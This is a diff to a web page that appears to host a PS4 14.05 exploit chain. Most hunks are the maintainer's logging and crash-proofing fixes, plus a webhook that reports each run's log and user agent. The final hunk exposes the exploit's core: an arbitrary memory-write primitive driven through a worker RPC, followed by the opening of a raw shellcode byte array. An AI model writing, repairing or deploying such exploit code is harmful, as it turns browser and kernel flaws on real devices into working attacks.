@@ -29,7 +29,15 @@
      consoles whose fd table had fewer free slots than the original
      author's), and the qMode===0 race loss is logged as X1408S-NOWIN
      instead of returning silently. Terminal error tags now show the fail
-     screen instead of leaving the spinner running forever. */
+     screen instead of leaving the spinner running forever;
+   - the ?log=1 view renders the log batched and capped (the original chain
+     never rendered a scrolling log -- rebuilding the whole log on every line
+     cost so much DOM churn that memory-starved consoles died with "not
+     enough free memory"; drawing is now throttled, trimmed and crash-proof,
+     so log mode is as light as plain mode);
+   - rig RPC failures are logged as X1408S-RPCERR at the source, uncaught
+     window errors as X1408S-JSERR, and every webhook attachment carries a
+     TYPE line so pasted logs are self-identifying. */
 
 (function () {
   var params = new URLSearchParams(location.search || location.hash.slice(1));
@@ -56,7 +64,15 @@
       window.__grSendWebhook(
         "PS4 14.05 | " + reason + " | attempt=" + att + "\n```\n" +
           body.slice(-1500).replace(/```/g, "'''") + "\n```",
-        "UA: " + navigator.userAgent + "\n\n" + body,
+        /* port fix: TYPE line first -- a pasted attachment now says what it
+           is (PROGRESS = still running, not a result). */
+        "TYPE: " + reason + " | attempt=" + att + " | " +
+          (reason === "PROGRESS"
+            ? "the chain is STILL RUNNING -- this is only a progress update, not a result"
+            : reason === "STARTED"
+              ? "the chain just started"
+              : "terminal result") +
+          "\nUA: " + navigator.userAgent + "\n\n" + body,
         "ps4-1405-" + reason.toLowerCase().replace(/[^a-z0-9]+/g, "-") + ".txt",
         !!sync
       );
@@ -69,20 +85,40 @@
     return String(t).replace(/&/g, "&amp;").replace(/</g, "&lt;");
   }
 
+  /* port fix: the original chain never rendered a scrolling log -- its plog
+     only moved a progress bar. Rebuilding the whole 400-line log in the DOM
+     on EVERY line (the old code here) meant ~150+ full DOM teardown/rebuilds
+     per attempt, which on memory-starved PS4 consoles died with "not enough
+     free memory" mid-run -- exactly the runs this host needs logs from.
+     Now: batched (at most one redraw per 250ms), capped to the last 150
+     lines, and a DOM failure while drawing trims the log instead of killing
+     the chain. The webhook still gets the full 400-line text. */
+  var drawPending = false;
   function drawLines() {
-    if (!(SHOW_LOG && outEl)) return;
-    outEl.innerHTML = lines.map(function (l) {
-      l = esc(l);
-      var c = /FAIL|ERROR|THREW|NOWIN/i.test(l)
-        ? "bad"
-        : /RETRY|WARN/i.test(l)
-          ? "warn"
-          : /DONE|OK|WIN|FOUND|READY/i.test(l)
-            ? "ok"
-            : "";
-      return c ? '<span class="' + c + '">' + l + "</span>" : l;
-    }).join("\n");
-    outEl.scrollTop = outEl.scrollHeight;
+    if (!(SHOW_LOG && outEl) || drawPending) return;
+    drawPending = true;
+    setTimeout(function () {
+      drawPending = false;
+      try {
+        var show = lines.slice(-150);
+        outEl.innerHTML = show.map(function (l) {
+          l = esc(l);
+          var c = /FAIL|ERROR|ERR|THREW|NOWIN/i.test(l)
+            ? "bad"
+            : /RETRY|WARN/i.test(l)
+              ? "warn"
+              : /DONE|OK|WIN|FOUND|READY/i.test(l)
+                ? "ok"
+                : "";
+          return c ? '<span class="' + c + '">' + l + "</span>" : l;
+        }).join("\n");
+        outEl.scrollTop = outEl.scrollHeight;
+      } catch (e) {
+        /* drawing failed (likely out of memory): shrink what we keep and
+           carry on -- the chain itself must never die for the log's sake. */
+        try { if (lines.length > 60) lines = lines.slice(-60); } catch (e2) {}
+      }
+    }, 250);
   }
 
   function state(t) {
@@ -117,10 +153,12 @@
   function plog(tag, detail) {
     var text = String(tag || "") +
       (detail === undefined || detail === null || detail === "" ? "" : " " + String(detail));
-    lines.push(text);
-    if (lines.length > 400) lines.shift();
-    drawLines();
-    state(text);
+    try {
+      lines.push(text);
+      if (lines.length > 400) lines.shift();
+      drawLines();
+      state(text);
+    } catch (e) {} /* port fix: logging must never kill the chain */
     lastActivity = Date.now();
     if (tag === "X1408S-DONE") {
       TERM.done = true;
@@ -162,15 +200,31 @@
      spinning until the 5-minute backstop. */
   var lastSentN = 0;
   var progressIv = setInterval(function () {
-    if (finished || TERM.done) { clearInterval(progressIv); return; }
-    if (lines.length > lastSentN) {
-      lastSentN = lines.length;
-      whSend("PROGRESS", false);
-    }
-    if (Date.now() - lastActivity > 120000) {
-      plog("X1408S-STALLED", "no new log lines for 120s");
-    }
+    try {
+      if (finished || TERM.done) { clearInterval(progressIv); return; }
+      if (lines.length > lastSentN) {
+        lastSentN = lines.length;
+        whSend("PROGRESS", false);
+      }
+      if (Date.now() - lastActivity > 120000) {
+        plog("X1408S-STALLED", "no new log lines for 120s");
+      }
+    } catch (e) {} /* port fix: the fail-safe itself must never die */
   }, 30000);
+
+  /* port fix: last-resort visibility for errors the chain's own try/catches
+     cannot see. Resource-load errors (no e.message) are ignored on purpose.
+     Note: this WebKit has no "unhandledrejection" event, so the chain's
+     awaits are guarded individually instead (see the port fixes below). */
+  try {
+    window.addEventListener("error", function (e) {
+      try {
+        if (e && e.message && !finished && !TERM.done) {
+          plog("X1408S-JSERR", String(e.message) + (e.lineno ? " @" + e.lineno : ""));
+        }
+      } catch (err) {}
+    });
+  } catch (eH) {}
 
   try {
 
@@ -1070,7 +1124,7 @@ function run(){
                   }
                   plog("X1408S-PARKS","n="+parkRigs.length);
                   
-                  var wr64only=async function(addr,val){ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); };
+                  var wr64only=async function(addr,val){ try{ await rig1.rpc("writeU32", Number(addr&0xffffffffn), Number((addr>>32n)&0xffffffffn), [Number(val&0xffffffffn), Number((val>>32n)&0xffffffffn)]); }catch(e){ plog("X1408S-RPCERR","rig1 writeU32: "+String(e)); throw e; } }; /* port fix: a dead worker rig is now labelled at the source instead of a bare WORKER-ERR */
                   var sh=[
                     0x49,0x8b,0x40,0x08,
                     0x48,0x8b,0x40,0x48,
